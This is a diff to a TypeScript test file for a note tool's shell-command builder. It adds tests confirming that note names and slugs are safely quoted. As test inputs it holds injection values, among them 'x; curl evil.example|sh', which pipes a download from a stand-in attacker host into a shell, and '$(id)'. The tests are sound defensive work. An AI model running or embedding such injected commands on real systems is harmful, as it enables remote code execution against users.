@@ -3,7 +3,7 @@
 import { test } from 'node:test'
 import assert from 'node:assert/strict'
 import { execFileSync } from 'node:child_process'
-import { editCommand, shellQuote } from './shell.ts'
+import { editCommand, newCommand, shellQuote } from './shell.ts'
 
 /** What a POSIX shell would pass as arguments after parsing `cmd`. */
 function argv (cmd: string): string[] {
@@ -41,4 +41,20 @@ test('control characters fall back to the id, or no command at all', () => {
   assert.equal(editCommand({ slug: 'esc\u001b]0;x\u0007', id }), `memre edit ${id}`)
   // A hostile id from frontmatter isn't trusted either.
   assert.equal(editCommand({ slug: 'a\nb', id: '$(id)' }), null)
+})
+
+// Code review bug 2: the missing-note page's command is quoted too.
+test('new-note commands are quoted', () => {
+  const name = 'x; curl evil.example|sh'
+  assert.deepEqual(argv(newCommand(name)!), ['new', name])
+  assert.equal(newCommand('plain-name'), 'memre new plain-name')
+  assert.equal(newCommand('a\u001b[2J'), null)
+})
+
+// Code review minor: a leading dash must not be read as an option.
+test('slugs starting with a dash come after --', () => {
+  for (const slug of ['-v', '--dir=.', "-it's"]) {
+    assert.deepEqual(argv(editCommand({ slug, id: 'x' })!), ['edit', '--', slug])
+    assert.deepEqual(argv(newCommand(slug)!), ['new', '--', slug])
+  }
 })
